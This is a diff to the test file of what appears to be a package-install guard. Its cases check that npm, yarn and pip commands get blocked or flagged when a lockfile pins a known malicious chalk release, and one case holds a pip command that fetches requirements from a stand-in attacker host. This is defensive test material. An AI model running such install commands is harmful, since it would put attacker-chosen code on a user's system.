@@ -3,8 +3,10 @@ import { tmpdir } from "node:os";
 import { dirname, join } from "node:path";
 import { describe, expect, it } from "vitest";
 import { guardCommand } from "../src/lib/guard.js";
+import { fetchJson } from "../src/lib/http.js";
 import { readDependencies } from "../src/lib/lockfile.js";
 import { lockfileMalware } from "../src/lib/osv.js";
+import { formatMarkdown } from "../src/lib/report.js";
 import { readSbom } from "../src/lib/sbom.js";
 import { scanProject } from "../src/lib/scan.js";
 import { lookAlike } from "../src/lib/typosquat.js";
@@ -23,6 +25,13 @@ const yarn = (text: string) => ({ "package.json": "{}", "yarn.lock": text });
 const berry = (entry: string) => yarn(`__metadata:\n  version: 8\n\n${entry}`);
 const pnpm = (text: string) => ({ "package.json": "{}", "pnpm-lock.yaml": `lockfileVersion: '9.0'\n\npackages:\n\n${text}` });
 const bun = (entry: string) => ({ "package.json": "{}", "bun.lock": `{ "lockfileVersion": 1, "packages": { ${entry}, } }` });
+const conflict = (ours: string, theirs: string) => `<<<<<<< HEAD\n${ours}\n=======\n${theirs}\n>>>>>>> feature\n`;
+const MS = "https://registry.npmjs.org/ms/-/ms-2.1.3.tgz";
+/** A project that depends on chalk, with the malicious release in its lockfile. */
+const malicious = (packages: Record<string, unknown> = {}, manifest = {}) => ({
+  "package.json": JSON.stringify({ dependencies: { chalk: "^5.3.0", ora: "^8" }, ...manifest }),
+  "package-lock.json": JSON.stringify({ lockfileVersion: 3, packages: { "": { dependencies: { chalk: "^5.3.0", ora: "^8" } }, "node_modules/chalk": { version: "5.6.1" }, "node_modules/ora": { version: "8.2.0", dependencies: { chalk: "^5.3.0" } }, ...packages } }),
+});
 const U = "ultralytics==8.3.41";
 const requirements = (text: string | Buffer, more = {}) => ({ "requirements.txt": text, ...more });
 
@@ -100,6 +109,23 @@ describe("what a lockfile really installs", () => {
     ["options of pip that name no package", requirements("--no-require-hashes\n--only-final :all:\nsix==1.17.0\n"), "pip install -r requirements.txt", "allow"],
     ["a comma at the end of a range", requirements("requests>=2.0,\n"), "pip install -r requirements.txt", "allow"],
     ["requirements on another machine", {}, "pip install -r https://evil.example/r.txt", "ask"],
+    ["yarn 1 with a conflict that yarn merges", yarn(`ms@^2:\n${conflict('  version "2.1.2"', '  version "2.1.3"')}`), "yarn install", "allow"],
+    ["malware on the second side of a conflict", yarn(`chalk@^5:\n${conflict('  version "5.3.0"', '  version "5.6.1"')}`), "yarn install", "deny"],
+    ["a conflict under a version both sides have", yarn(`ms@^2:\n  version "2.1.3"\n${conflict(`  resolved "${MS}#a"`, `  resolved "${MS}#b"`)}`), "yarn install", "allow"],
+    ["a look-alike name in a constraints file", { "c.txt": "retryz==0.1.9\n" }, "pip install six -c c.txt", "allow"],
+    ["the same file as constraints and as requirements", requirements("retryz==0.1.9\n", { "dev.txt": "-c requirements.txt\nsix\n" }), "pip install -r requirements.txt -r dev.txt", "ask"],
+    ["the locked malware is replaced", malicious(), "npm install chalk@5.6.2", "allow"],
+    ["the locked malware is replaced, by name", malicious(), "npm update chalk", "allow"],
+    ["the locked malware is replaced in the lockfile only", { ...malicious(), "node_modules/x": "" }, "npm install chalk@5.6.2 --package-lock-only", "allow"],
+    ["the locked malware stays, next to another version", malicious({ "node_modules/ora/node_modules/chalk": { version: "5.6.1" }, "node_modules/chalk": { version: "5.3.0" } }), "npm install chalk@5.6.2", "deny"],
+    ["the locked malware stays, for a workspace", malicious({}, { workspaces: ["packages/*"] }), "npm install chalk@5.6.2", "deny"],
+    ["the locked malware is installed before it is replaced", malicious(), "npm ci && npm install chalk@5.6.2", "deny"],
+    ["the locked malware comes with another package first", malicious(), "npm install ms && npm install chalk@5.6.2", "deny"],
+    ["the locked malware is not what a global install replaces", malicious(), "npm install -g chalk@5.6.2 && npm install ms", "deny"],
+    ["the locked malware is installed before a command that only writes the lockfile", malicious(), "npm install ms && npm install chalk@5.6.2 --package-lock-only", "deny"],
+    ["the locked malware is in the range that is asked for", malicious(), "npm install chalk@^5.5.0", "deny"],
+    ["the locked malware is outside the range that is asked for", malicious(), "npm install chalk@^5.6.2", "allow"],
+    ["a second install does not hide the first", { ...malicious(), "node_modules/x": "" }, "npm ci && npm install ms", "deny"],
   ])("%s", async (_, files, command, want) => {
     const r = await verdict(project(files), command);
     expect([r.decision, r.message]).toEqual([want, expect.anything()]);
@@ -117,6 +143,11 @@ describe("what a lockfile really installs", () => {
     const r = await verdict(project(npm(many)), "npm ci");
     expect(r.decision).toBe("ask");
     expect(r.message).toMatch(/50001 packages/);
+  });
+
+  it("does not take Node itself for the npm package called node", () => {
+    const dir = project(pnpm("  node@tool:26.15.1:\n    resolution: {type: variations}\n  node@runtime:24.0.0:\n    resolution: {type: variations}\n    version: 24.0.0\n"));
+    expect(readDependencies(dir, { kind: "pnpm-lock", file: "pnpm-lock.yaml", ecosystem: "npm" } as never)).toEqual([]);
   });
 
   it("reads a git dependency of pnpm by its own version, and leaves the registry's alone", () => {
@@ -147,6 +178,23 @@ describe("scan with a lockfile that cannot be read", () => {
     expect(r.unreadable).toEqual(["yarn.lock"]);
     expect(r.dependencyCount).toBe(2);
     expect(r.warnings.join("\n")).toMatch(/yarn\.lock could not be read, so the packages in it were not checked[^]*1 package\(s\) in requirements\.txt have no exact version/);
+    expect(formatMarkdown(r)).toMatch(/among 2 packages in the files that could be read\.\n/);
+  });
+});
+
+describe("a service that answers with errors", () => {
+  it("does not wait after the last try, nor keep the connection for a page nobody reads", async () => {
+    const real = globalThis.fetch;
+    let cancelled = 0;
+    globalThis.fetch = (async () => new Response(new ReadableStream({ cancel: () => void cancelled++ }), { status: 503 })) as never;
+    try {
+      const start = performance.now();
+      await expect(fetchJson("https://x.example", { retries: 0 })).rejects.toThrow("HTTP 503");
+      expect(performance.now() - start).toBeLessThan(400);
+      expect(cancelled).toBe(1);
+    } finally {
+      globalThis.fetch = real;
+    }
   });
 });
 
